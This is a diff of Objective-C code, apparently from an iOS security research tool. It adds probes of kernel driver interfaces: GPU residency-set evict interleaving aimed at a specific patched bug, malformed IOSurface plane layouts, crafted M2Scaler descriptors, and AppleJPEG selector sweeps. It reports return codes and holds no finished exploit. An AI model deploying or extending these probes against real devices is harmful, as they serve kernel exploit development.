@@ -1603,9 +1603,57 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                         if ([rSetImm respondsToSelector:endResSel]) ((void (*)(id, SEL))[rSetImm methodForSelector:endResSel])(rSetImm, endResSel);
                         if ([rSetImm respondsToSelector:invResSel]) ((void (*)(id, SEL))[rSetImm methodForSelector:invResSel])(rSetImm, invResSel);
                     }
-                    [report appendFormat:@"  MTLResidencySet evict: q=%d imm=%d sz=(%llu->%llu) k28=(0x%x:0x%llx,0x%x:0x%llx) rsels=[%@]\n",
+                    // Two-set shared allocation residency/evict interleaving (27.2->27.3 IOGPUGroupMemory::evict target)
+                    NSString *twoSetInfo = @"skip";
+                    id rSetA = ((id (*)(id, SEL, id, NSError **))[mtlDev methodForSelector:newResSel])(mtlDev, newResSel, rDesc, &rErr);
+                    id rSetB = ((id (*)(id, SEL, id, NSError **))[mtlDev methodForSelector:newResSel])(mtlDev, newResSel, rDesc, &rErr);
+                    if (rSetA && rSetB && mtlQ && [mtlQ respondsToSelector:qAddResSel]) {
+                        NSMutableArray *sharedBufs = [NSMutableArray arrayWithCapacity:8];
+                        for (int sbi = 0; sbi < 8; sbi++) {
+                            id sb = [mtlDev respondsToSelector:bufLenSel] ?
+                                ((id (*)(id, SEL, NSUInteger, NSUInteger))[mtlDev methodForSelector:bufLenSel])(mtlDev, bufLenSel, 65536, 0) : nil;
+                            if (sb) {
+                                [sharedBufs addObject:sb];
+                                if ([rSetA respondsToSelector:addAllocSel]) ((void (*)(id, SEL, id))[rSetA methodForSelector:addAllocSel])(rSetA, addAllocSel, sb);
+                                if ([rSetB respondsToSelector:addAllocSel]) ((void (*)(id, SEL, id))[rSetB methodForSelector:addAllocSel])(rSetB, addAllocSel, sb);
+                            }
+                        }
+                        if ([rSetA respondsToSelector:commitResSel]) ((void (*)(id, SEL))[rSetA methodForSelector:commitResSel])(rSetA, commitResSel);
+                        if ([rSetB respondsToSelector:commitResSel]) ((void (*)(id, SEL))[rSetB methodForSelector:commitResSel])(rSetB, commitResSel);
+                        if ([rSetA respondsToSelector:reqResSel]) ((void (*)(id, SEL))[rSetA methodForSelector:reqResSel])(rSetA, reqResSel);
+                        if ([rSetB respondsToSelector:reqResSel]) ((void (*)(id, SEL))[rSetB methodForSelector:reqResSel])(rSetB, reqResSel);
+                        ((void (*)(id, SEL, id))[mtlQ methodForSelector:qAddResSel])(mtlQ, qAddResSel, rSetA);
+                        ((void (*)(id, SEL, id))[mtlQ methodForSelector:qAddResSel])(mtlQ, qAddResSel, rSetB);
+                        id cb1 = [mtlQ respondsToSelector:qCmdBufSel] ? ((id (*)(id, SEL))[mtlQ methodForSelector:qCmdBufSel])(mtlQ, qCmdBufSel) : nil;
+                        if (cb1 && [cb1 respondsToSelector:cbCommitSel]) ((void (*)(id, SEL))[cb1 methodForSelector:cbCommitSel])(cb1, cbCommitSel);
+                        uint64_t szA1 = [rSetA respondsToSelector:allocSzSel] ? ((uint64_t (*)(id, SEL))[rSetA methodForSelector:allocSzSel])(rSetA, allocSzSel) : 0;
+                        uint64_t szB1 = [rSetB respondsToSelector:allocSzSel] ? ((uint64_t (*)(id, SEL))[rSetB methodForSelector:allocSzSel])(rSetB, allocSzSel) : 0;
+                        for (id sb in sharedBufs) {
+                            if ([rSetA respondsToSelector:rmAllocSel]) ((void (*)(id, SEL, id))[rSetA methodForSelector:rmAllocSel])(rSetA, rmAllocSel, sb);
+                        }
+                        if ([rSetA respondsToSelector:commitResSel]) ((void (*)(id, SEL))[rSetA methodForSelector:commitResSel])(rSetA, commitResSel);
+                        [sharedBufs removeAllObjects];
+                        id cb2 = [mtlQ respondsToSelector:qCmdBufSel] ? ((id (*)(id, SEL))[mtlQ methodForSelector:qCmdBufSel])(mtlQ, qCmdBufSel) : nil;
+                        if (cb2 && [cb2 respondsToSelector:cbCommitSel]) {
+                            ((void (*)(id, SEL))[cb2 methodForSelector:cbCommitSel])(cb2, cbCommitSel);
+                            if ([cb2 respondsToSelector:cbWaitSel]) ((void (*)(id, SEL))[cb2 methodForSelector:cbWaitSel])(cb2, cbWaitSel);
+                        }
+                        if (cb1 && [cb1 respondsToSelector:cbWaitSel]) ((void (*)(id, SEL))[cb1 methodForSelector:cbWaitSel])(cb1, cbWaitSel);
+                        uint64_t szA2 = [rSetA respondsToSelector:allocSzSel] ? ((uint64_t (*)(id, SEL))[rSetA methodForSelector:allocSzSel])(rSetA, allocSzSel) : 0;
+                        uint64_t szB2 = [rSetB respondsToSelector:allocSzSel] ? ((uint64_t (*)(id, SEL))[rSetB methodForSelector:allocSzSel])(rSetB, allocSzSel) : 0;
+                        if ([mtlQ respondsToSelector:qRemResSel]) {
+                            ((void (*)(id, SEL, id))[mtlQ methodForSelector:qRemResSel])(mtlQ, qRemResSel, rSetA);
+                            ((void (*)(id, SEL, id))[mtlQ methodForSelector:qRemResSel])(mtlQ, qRemResSel, rSetB);
+                        }
+                        if ([rSetA respondsToSelector:endResSel]) ((void (*)(id, SEL))[rSetA methodForSelector:endResSel])(rSetA, endResSel);
+                        if ([rSetB respondsToSelector:endResSel]) ((void (*)(id, SEL))[rSetB methodForSelector:endResSel])(rSetB, endResSel);
+                        if ([rSetA respondsToSelector:invResSel]) ((void (*)(id, SEL))[rSetA methodForSelector:invResSel])(rSetA, invResSel);
+                        if ([rSetB respondsToSelector:invResSel]) ((void (*)(id, SEL))[rSetB methodForSelector:invResSel])(rSetB, invResSel);
+                        twoSetInfo = [NSString stringWithFormat:@"A(%llu->%llu),B(%llu->%llu)", szA1, szA2, szB1, szB2];
+                    }
+                    [report appendFormat:@"  MTLResidencySet evict: q=%d imm=%d sz=(%llu->%llu) k28=(0x%x:0x%llx,0x%x:0x%llx) twoSet=[%@] rsels=[%@]\n",
                      (int)qAttached, evImmOk, evSz1, evSz2, k28e1, g28e1[1], k28e2, g28e2[1],
-                     resSelProbe.count ? [resSelProbe componentsJoinedByString:@","] : @"none"];
+                     twoSetInfo, resSelProbe.count ? [resSelProbe componentsJoinedByString:@","] : @"none"];
                 }
             } else {
                 [report appendFormat:@"  MTLResidencySet: nil err=%@\n", rErr ? rErr.localizedDescription : @"none"];
@@ -4023,6 +4071,7 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
             // IOSA 27.0.1 Mach-O cstring key discovery + symbol presence + large M2 struct sweep (>664B)
             [KPLog.shared append:@"[iokit.selectors] IOSA cstring/m2big start"];
             NSMutableArray<NSString *> *isaCStrings = [NSMutableArray array];
+            NSMutableArray<NSString *> *isaExtraCStrings = [NSMutableArray array];
             Dl_info isaDl = {0};
             if (dladdr((const void *)fTransfer, &isaDl) && isaDl.dli_fbase) {
                 unsigned long secSz = 0;
@@ -4031,7 +4080,7 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                 if (secPtr && secSz > 0 && secSz < (1024 * 1024) && KPSafeReadU8((vm_address_t)secPtr, 0, &chk0)) {
                     size_t pos = 0;
                     vm_size_t lastCheckedPage = (vm_size_t)-1;
-                    while (pos < secSz && isaCStrings.count < 40) {
+                    while (pos < secSz && (isaCStrings.count < 40 || isaExtraCStrings.count < 48)) {
                         vm_size_t curPage = ((vm_address_t)secPtr + pos) >> 14;
                         if (curPage != lastCheckedPage) {
                             uint8_t pChk = 0;
@@ -4040,15 +4089,27 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                         }
                         const char *s = (const char *)(secPtr + pos);
                         size_t slen = strnlen(s, secSz - pos);
-                        if (slen > 3 && slen < 96 &&
-                            (strstr(s, "IOSurfaceAccelerator") != NULL || strstr(s, "Comm") != NULL ||
-                             strstr(s, "HCU") != NULL || strstr(s, "Tile") != NULL ||
-                             strstr(s, "Histogram") != NULL || strstr(s, "Diag") != NULL ||
-                             strstr(s, "Region") != NULL || strstr(s, "Transform") != NULL ||
-                             strstr(s, "Filter") != NULL || strstr(s, "ASE") != NULL ||
-                             strstr(s, "HDR") != NULL)) {
-                            NSString *nsStr = [NSString stringWithUTF8String:s];
-                            if (nsStr && ![isaCStrings containsObject:nsStr]) [isaCStrings addObject:nsStr];
+                        if (slen > 3 && slen < 96) {
+                            BOOL hit1 = (strstr(s, "IOSurfaceAccelerator") != NULL || strstr(s, "Comm") != NULL ||
+                                         strstr(s, "HCU") != NULL || strstr(s, "Tile") != NULL ||
+                                         strstr(s, "Histogram") != NULL || strstr(s, "Diag") != NULL ||
+                                         strstr(s, "Region") != NULL || strstr(s, "Transform") != NULL ||
+                                         strstr(s, "Filter") != NULL || strstr(s, "ASE") != NULL ||
+                                         strstr(s, "HDR") != NULL);
+                            BOOL hit2 = (strstr(s, "Offset") != NULL || strstr(s, "Plane") != NULL ||
+                                         strstr(s, "Interchange") != NULL || strstr(s, "Subrect") != NULL ||
+                                         strstr(s, "Rect") != NULL || strstr(s, "Crop") != NULL ||
+                                         strstr(s, "Scale") != NULL || strstr(s, "Custom") != NULL);
+                            if (hit1) {
+                                NSString *nsStr = [NSString stringWithUTF8String:s];
+                                if (nsStr) {
+                                    if (isaCStrings.count < 40 && ![isaCStrings containsObject:nsStr]) [isaCStrings addObject:nsStr];
+                                    else if (isaExtraCStrings.count < 48 && ![isaCStrings containsObject:nsStr] && ![isaExtraCStrings containsObject:nsStr]) [isaExtraCStrings addObject:nsStr];
+                                }
+                            } else if (hit2 && isaExtraCStrings.count < 48) {
+                                NSString *nsStr = [NSString stringWithUTF8String:s];
+                                if (nsStr && ![isaExtraCStrings containsObject:nsStr]) [isaExtraCStrings addObject:nsStr];
+                            }
                         }
                         pos += slen + 1;
                     }
@@ -4131,14 +4192,40 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
             };
             IOSurfaceRef nvTight = IOSurfaceCreate((__bridge CFDictionaryRef)nvTightProps);
             kern_return_t nvTightKr = (nvTight && dstDeep) ? fTransfer(accel, nvTight, dstDeep, NULL, NULL, NULL, NULL) : (kern_return_t)0xe00002c7;
+            // 27.3 validateBufferRegions / TransformSurfaceData / unaligned 420v plane offset probes
+            kern_return_t nvUnalKr = (kern_return_t)0xe00002c7, trZeroDataKr = (kern_return_t)0xe00002c7, trData16Kr = (kern_return_t)0xe00002c7;
+            NSDictionary *nvUnalProps = @{
+                (__bridge NSString *)kIOSurfaceWidth: @64,
+                (__bridge NSString *)kIOSurfaceHeight: @64,
+                (__bridge NSString *)kIOSurfacePixelFormat: @((uint32_t)'420v'),
+                (__bridge NSString *)kIOSurfaceAllocSize: @16384,
+                @"IOSurfacePlaneInfo": @[
+                    @{ @"IOSurfacePlaneWidth": @64, @"IOSurfacePlaneHeight": @64, @"IOSurfacePlaneBytesPerRow": @64, @"IOSurfacePlaneOffset": @64, @"IOSurfacePlaneSize": @4096 },
+                    @{ @"IOSurfacePlaneWidth": @32, @"IOSurfacePlaneHeight": @32, @"IOSurfacePlaneBytesPerRow": @64, @"IOSurfacePlaneOffset": @4160, @"IOSurfacePlaneSize": @2048 }
+                ]
+            };
+            IOSurfaceRef nvUnal = IOSurfaceCreate((__bridge CFDictionaryRef)nvUnalProps);
+            if (nvUnal && dstDeep) {
+                @try { nvUnalKr = fTransfer(accel, nvUnal, dstDeep, NULL, NULL, NULL, NULL); }
+                @catch (NSException *ex) { (void)ex; nvUnalKr = (kern_return_t)0xe00002bc; }
+            }
+            if (nvUnal) CFRelease(nvUnal);
+            if (fTransform && dstDeep) {
+                @try { trZeroDataKr = fTransform(accel, liveSurf, dstDeep, (__bridge CFDictionaryRef)@{ @"TransformSurfaceData": [NSData data] }, NULL, NULL, NULL, NULL); }
+                @catch (NSException *ex) { (void)ex; trZeroDataKr = (kern_return_t)0xe00002bc; }
+                @try { trData16Kr = fTransform(accel, liveSurf, dstDeep, (__bridge CFDictionaryRef)@{ @"TransformSurfaceData": [NSMutableData dataWithLength:16] }, NULL, NULL, NULL, NULL); }
+                @catch (NSException *ex) { (void)ex; trData16Kr = (kern_return_t)0xe00002bc; }
+            }
             if (nvTight) CFRelease(nvTight);
             if (dstDeep) CFRelease(dstDeep);
 
-            [report appendFormat:@"  IOSA deep: syms=(diag=%d,setP=%d,hist=%d,flt=%d) m2Big=[%@] commDeep=[%@] nvTight=0x%x cstrs=[%@]\n",
+            [report appendFormat:@"  IOSA deep: syms=(diag=%d,setP=%d,hist=%d,flt=%d) m2Big=[%@] commDeep=[%@] nvTight=0x%x nvUnal=0x%x trData=(0:0x%x,16:0x%x) cstrs=[%@] cstrs2=[%@]\n",
              (int)hasGetDiag, (int)hasSetProps, (int)hasGetHist, (int)hasSetFilter,
              m2BigHits.count ? [m2BigHits componentsJoinedByString:@","] : @"none",
              [commDeep componentsJoinedByString:@","], (unsigned)nvTightKr,
-             [isaCStrings componentsJoinedByString:@"|"]];
+             (unsigned)nvUnalKr, (unsigned)trZeroDataKr, (unsigned)trData16Kr,
+             [isaCStrings componentsJoinedByString:@"|"],
+             [isaExtraCStrings componentsJoinedByString:@"|"]];
 
             // M2Scaler Direct Pointer-Trap Audit (27.0.1 vs 27.2 sel=4,7,8,9,10,11 + CommApi extra shapes)
             [KPLog.shared append:@"[iokit.selectors] M2Scaler direct ptr-traps start"];
@@ -4480,6 +4567,34 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                                   (unsigned)bigSmallKr, smallAllocSz, smallWEnd, smallWTail,
                                                   [s1Rej componentsJoinedByString:@","],
                                                   [s1Small componentsJoinedByString:@","]]];
+                            // Test sel[1] 432B descriptor with 2-plane 420v surfaces and plane-slot values (0x110..0x188)
+                            NSDictionary *p2Props = @{
+                                (__bridge NSString *)kIOSurfaceWidth: @64,
+                                (__bridge NSString *)kIOSurfaceHeight: @64,
+                                (__bridge NSString *)kIOSurfacePixelFormat: @((uint32_t)'420v'),
+                                @"IOSurfacePlaneInfo": @[
+                                    @{ @"IOSurfacePlaneWidth": @64, @"IOSurfacePlaneHeight": @64, @"IOSurfacePlaneBytesPerRow": @64, @"IOSurfacePlaneOffset": @0, @"IOSurfacePlaneSize": @4096 },
+                                    @{ @"IOSurfacePlaneWidth": @32, @"IOSurfacePlaneHeight": @32, @"IOSurfacePlaneBytesPerRow": @64, @"IOSurfacePlaneOffset": @4096, @"IOSurfacePlaneSize": @2048 }
+                                ]
+                            };
+                            IOSurfaceRef p2Src = IOSurfaceCreate((__bridge CFDictionaryRef)p2Props);
+                            IOSurfaceRef p2Dst = IOSurfaceCreate((__bridge CFDictionaryRef)p2Props);
+                            if (p2Src && p2Dst) {
+                                memset(s1Scan, 0, 432);
+                                wBlit[0] = IOSurfaceGetID(p2Src);
+                                wBlit[1] = IOSurfaceGetID(p2Dst);
+                                wBlit[0x48 / 4] = 64; wBlit[0x4c / 4] = 64;
+                                wBlit[0x68 / 4] = 64; wBlit[0x6c / 4] = 64;
+                                wBlit[0x70 / 4] = 64; wBlit[0x74 / 4] = 64;
+                                kern_return_t p2Base = io->callMethod(m2C5, 1, NULL, 0, s1Scan, 432, NULL, NULL, NULL, NULL);
+                                wBlit[0x110 / 4] = 1U;
+                                kern_return_t p2S110 = io->callMethod(m2C5, 1, NULL, 0, s1Scan, 432, NULL, NULL, NULL, NULL);
+                                wBlit[0x110 / 4] = 0U; wBlit[0x138 / 4] = 1U;
+                                kern_return_t p2S138 = io->callMethod(m2C5, 1, NULL, 0, s1Scan, 432, NULL, NULL, NULL, NULL);
+                                [s1OffHits addObject:[NSString stringWithFormat:@"p2(base=0x%x,110=0x%x,138=0x%x)", (unsigned)p2Base, (unsigned)p2S110, (unsigned)p2S138]];
+                            }
+                            if (p2Src) CFRelease(p2Src);
+                            if (p2Dst) CFRelease(p2Dst);
                         }
                         if (dstS1) CFRelease(dstS1);
                     }
@@ -4765,6 +4880,52 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
             }
         }
         [report appendFormat:@"  AppleJPEG.framework: loaded=YES syms=[%@]\n", [ajPresent componentsJoinedByString:@","]];
+        NSMutableArray<NSString *> *ajCStrings = [NSMutableArray array];
+        void *ajCreateSym = dlsym(ajFw, "applejpeg_decode_create");
+        Dl_info ajDl = {0};
+        if (ajCreateSym && dladdr(ajCreateSym, &ajDl) && ajDl.dli_fbase) {
+            unsigned long ajSecSz = 0;
+            const uint8_t *ajSec = getsectiondata((const struct mach_header_64 *)ajDl.dli_fbase, "__TEXT", "__cstring", &ajSecSz);
+            uint8_t ajChk = 0;
+            if (ajSec && ajSecSz > 0 && ajSecSz < (1024 * 1024) && KPSafeReadU8((vm_address_t)ajSec, 0, &ajChk)) {
+                size_t apos = 0;
+                vm_size_t ajLastPg = (vm_size_t)-1;
+                while (apos < ajSecSz && ajCStrings.count < 24) {
+                    vm_size_t curPg = ((vm_address_t)ajSec + apos) >> 14;
+                    if (curPg != ajLastPg) {
+                        uint8_t pChk = 0;
+                        if (!KPSafeReadU8((vm_address_t)ajSec, apos, &pChk)) break;
+                        ajLastPg = curPg;
+                    }
+                    const char *s = (const char *)(ajSec + apos);
+                    size_t slen = strnlen(s, ajSecSz - apos);
+                    if (slen > 3 && slen < 96 &&
+                        (strstr(s, "AppleJPEG") != NULL || strstr(s, "ajpeg") != NULL ||
+                         strstr(s, "UserClient") != NULL || strstr(s, "boundary") != NULL ||
+                         strstr(s, "IOSurface") != NULL)) {
+                        NSString *ns = [NSString stringWithUTF8String:s];
+                        if (ns && ![ajCStrings containsObject:ns]) [ajCStrings addObject:ns];
+                    }
+                    apos += slen + 1;
+                }
+            }
+        }
+        static const uint8_t minJpg[] = {
+            0xff,0xd8,0xff,0xe0,0x00,0x10,0x4a,0x46,0x49,0x46,0x00,0x01,0x01,0x00,0x00,0x01,0x00,0x01,0x00,0x00,
+            0xff,0xdb,0x00,0x43,0x00,
+            0x03,0x02,0x02,0x03,0x02,0x02,0x03,0x03,0x03,0x03,0x04,0x03,0x03,0x04,0x05,0x08,
+            0x05,0x05,0x04,0x04,0x05,0x0a,0x07,0x07,0x06,0x08,0x0c,0x0a,0x0c,0x0c,0x0b,0x0a,
+            0x0b,0x0b,0x0d,0x0e,0x12,0x10,0x0d,0x0e,0x11,0x0e,0x0b,0x0b,0x10,0x16,0x10,0x11,
+            0x13,0x14,0x15,0x15,0x15,0x0c,0x0f,0x17,0x18,0x16,0x14,0x18,0x12,0x14,0x15,0x14,
+            0xff,0xc0,0x00,0x0b,0x08,0x00,0x01,0x00,0x01,0x01,0x01,0x11,0x00,
+            0xff,0xc4,0x00,0x14,0x00,0x01,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,
+            0xff,0xda,0x00,0x08,0x01,0x01,0x00,0x00,0x3f,0x00,0x7f,0x00,0xff,0xd9
+        };
+        NSData *jpgData = [NSData dataWithBytes:minJpg length:sizeof(minJpg)];
+        UIImage *jpgImg = [UIImage imageWithData:jpgData];
+        CGSize jpgSz = jpgImg ? jpgImg.size : CGSizeZero;
+        [report appendFormat:@"  AppleJPEG probe: uiImg=%d(%.0fx%.0f) cstrs=[%@]\n",
+         jpgImg != nil, jpgSz.width, jpgSz.height, ajCStrings.count ? [ajCStrings componentsJoinedByString:@"|"] : @"none"];
     } else {
         [report appendString:@"  AppleJPEG.framework: UNAVAILABLE\n"];
     }
@@ -4788,9 +4949,9 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
             }
         }
         NSMutableArray<NSString *> *jpgHits = [NSMutableArray array];
-        uint8_t jpgIn[512] = {0};
+        uint8_t jpgIn[2048] = {0};
         if (liveSid) memcpy(jpgIn, &liveSid, sizeof(liveSid));
-        size_t jpgSzs[] = { 8, 16, 24, 32, 48, 64, 96, 128, 192, 256, 320, 512 };
+        size_t jpgSzs[] = { 8, 16, 24, 32, 48, 64, 96, 128, 192, 256, 320, 384, 512, 768, 1024, 1536, 2048 };
         for (uint32_t sel = 0; sel <= 16; sel++) {
             BOOL hit = NO;
             for (uint32_t scCnt = 1; scCnt <= 4 && !hit; scCnt++) {
@@ -4803,7 +4964,7 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                 }
             }
             for (size_t si = 0; si < sizeof(jpgSzs) / sizeof(jpgSzs[0]) && !hit; si++) {
-                uint8_t jOutSt[128] = {0}; size_t jOst = sizeof(jOutSt);
+                uint8_t jOutSt[256] = {0}; size_t jOst = sizeof(jOutSt);
                 kern_return_t r = io->callMethod(jpgConn, sel, NULL, 0, jpgIn, jpgSzs[si], NULL, NULL, jOutSt, &jOst);
                 if (r != (kern_return_t)0xe00002c7 && r != (kern_return_t)0xe00002c2) {
                     [jpgHits addObject:[NSString stringWithFormat:@"%u(st%zu)=0x%x(ost=%zu)", sel, jpgSzs[si], r, jOst]];
